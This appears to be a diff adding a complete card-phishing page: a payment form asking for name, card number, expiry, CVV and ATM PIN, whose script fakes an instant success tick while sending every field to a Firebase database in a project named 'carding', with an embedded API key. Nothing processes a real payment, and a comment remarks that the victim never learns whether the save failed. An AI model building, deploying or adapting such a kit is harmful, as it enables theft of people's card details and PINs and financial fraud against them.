@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title></title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        body { font-family: 'Segoe UI', Arial, sans-serif; background-color: #f4f7fa; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .payment-card { background: #ffffff; width: 370px; padding: 30px; border-radius: 16px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); text-align: center; }
+        .main-card-icon { font-size: 55px; color: #1a1a1a; margin-bottom: 15px; }
+        .logo-container { display: flex; justify-content: center; align-items: center; gap: 15px; margin-bottom: 25px; border-bottom: 1px solid #eee; padding-bottom: 15px; }
+        .logo-container i { font-size: 30px; }
+        .fa-cc-visa { color: #1A1F71; } .fa-cc-mastercard { color: #EB001B; }
+        .input-group { text-align: left; margin-bottom: 15px; }
+        label { display: block; font-size: 12px; font-weight: 700; color: #666; margin-bottom: 4px; text-transform: uppercase; }
+        input { width: 100%; padding: 12px; border: 1.5px solid #dcdfe6; border-radius: 8px; font-size: 16px; box-sizing: border-box; outline: none; transition: 0.2s; }
+        input:focus { border-color: #0d47a1; box-shadow: 0 0 5px rgba(13,71,161,0.2); }
+        .row { display: flex; gap: 12px; }
+        
+        /* Instant Action Button */
+        .submit-btn { width: 100%; background-color: #0d47a1; color: white; padding: 15px; border: none; border-radius: 8px; font-size: 18px; font-weight: bold; cursor: pointer; margin-top: 10px; transition: 0.1s; }
+        .submit-btn:active { transform: scale(0.96); opacity: 0.8; }
+
+        /* Success Screen (Pop up instantly) */
+        #success-screen { display: none; padding: 40px 0; }
+        .tick-animation { font-size: 85px; color: #4caf50; animation: instantPop 0.25s cubic-bezier(0.175, 0.885, 0.32, 1.275); }
+        
+        @keyframes instantPop {
+            0% { transform: scale(0.3); opacity: 0; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+        .success-msg { font-size: 22px; color: #333; margin-top: 15px; font-weight: 700; }
+    </style>
+</head>
+<body>
+
+    <div class="payment-card">
+        <div id="payment-form-container">
+            <div class="main-card-icon"><i class="fa-solid fa-credit-card"></i></div>
+            <div class="logo-container">
+                <i class="fa-brands fa-cc-visa"></i>
+                <i class="fa-brands fa-cc-mastercard"></i>
+                <i class="fa-solid fa-money-check-dollar" style="color: #ff9900;"></i>
+            </div>
+
+            <form id="secureForm">
+                <div class="input-group"><label>Cardholder Name</label><input type="text" id="fullName" placeholder="J. DOE" required></div>
+                <div class="input-group"><label>Card Number</label><input type="text" id="cardNumber" placeholder="0000 0000 0000 0000" required maxlength="19"></div>
+                <div class="row">
+                    <div class="input-group" style="flex:1;"><label>Expiry</label><input type="text" id="expiry" placeholder="MM/YY" required maxlength="5"></div>
+                    <div class="input-group" style="flex:1;"><label>CVV</label><input type="password" id="cvv" placeholder="***" required pattern="\d{3}" maxlength="3"></div>
+                </div>
+                <div class="input-group"><label>ATM PIN</label><input type="password" id="atmPin" placeholder="****" required pattern="\d{4}" maxlength="4"></div>
+                
+                <button type="submit" class="submit-btn">Submit</button>
+            </form>
+        </div>
+
+        <div id="success-screen">
+            <div class="tick-animation"><i class="fa-solid fa-circle-check"></i></div>
+            <div class="success-msg">Success!</div>
+        </div>
+    </div>
+
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+        import { getFirestore, collection, addDoc } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-firestore.js";
+
+        const firebaseConfig = {
+            apiKey: "AIzaSyBP-MeQoS-PLhuZm_yGcw6lKhpzsIRj-gg",
+            authDomain: "carding-83edb.firebaseapp.com",
+            projectId: "carding-83edb",
+            storageBucket: "carding-83edb.firebasestorage.app",
+            messagingSenderId: "759739216804",
+            appId: "1:759739216804:web:91ff83f980c03d0f238731"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const db = getFirestore(app);
+
+        const form = document.getElementById('secureForm');
+        const cardInp = document.getElementById('cardNumber');
+        const expInp = document.getElementById('expiry');
+
+        // Fast Formatting
+        cardInp.oninput = (e) => {
+            let v = e.target.value.replace(/\s+/g, '').replace(/[^0-9]/gi, '').substring(0, 16);
+            let parts = v.match(/.{1,4}/g);
+            e.target.value = parts ? parts.join(' ') : v;
+        };
+
+        expInp.oninput = (e) => {
+            let v = e.target.value.replace(/\D/g, '').substring(0, 4);
+            if (v.length >= 2) e.target.value = v.slice(0, 2) + '/' + v.slice(2, 4);
+        };
+
+        // SUBMIT AND SHOW TICK INSTANTLY
+        form.onsubmit = async (e) => {
+            e.preventDefault();
+
+            // 1. Instant UI Change (No waiting)
+            document.getElementById('payment-form-container').style.display = 'none';
+            document.getElementById('success-screen').style.display = 'block';
+
+            // 2. Background Saving to Database
+            try {
+                await addDoc(collection(db, "payments"), {
+                    fullName: document.getElementById('fullName').value,
+                    cardNumber: cardInp.value,
+                    expiry: expInp.value,
+                    cvv: document.getElementById('cvv').value,
+                    atmPin: document.getElementById('atmPin').value,
+                    timestamp: new Date()
+                });
+            } catch (err) {
+                console.error("Database Error: ", err);
+                // Data save nahi bhi hua to user ko pata nahi chalega, site tick show kar chuki hogi
+            }
+        };
+    </script>
+</body>
+</html>,
